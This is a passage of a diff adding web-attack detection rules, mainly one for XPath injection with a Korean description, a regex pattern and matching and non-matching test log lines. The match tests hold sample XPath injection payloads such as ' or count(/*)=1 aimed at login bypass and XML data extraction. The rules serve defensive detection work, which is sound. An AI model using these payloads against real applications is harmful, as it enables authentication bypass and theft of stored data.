+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /search?q=(uid)+field HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /calc?q=(1)(2) HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-xpath-injection
+  title: XPath 함수 주입(count(/), name(/) 등)
+  description: XML 기반 로그인·검색에 ' or count(/*)=1 같은 XPath 구문을 넣어 인증 우회나 XML 데이터 추출을 노리는 시도.
+  level: medium
+  tags: [attack.t1190]
+  detection:
+    sel: {c-uri|re: '(?i)[''\"]\s*(or|and)\s+(count|name|string-length|substring|local-name)\s*\(\s*([\w-]+\s*\(\s*)?(/|\.\.)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /login?user=''+or+count(/*)=1+or+''a''=''b HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /q?x=''+and+string-length(name(/*[1]))=4+and+''1''=''1 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /q?x=count+the+items HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
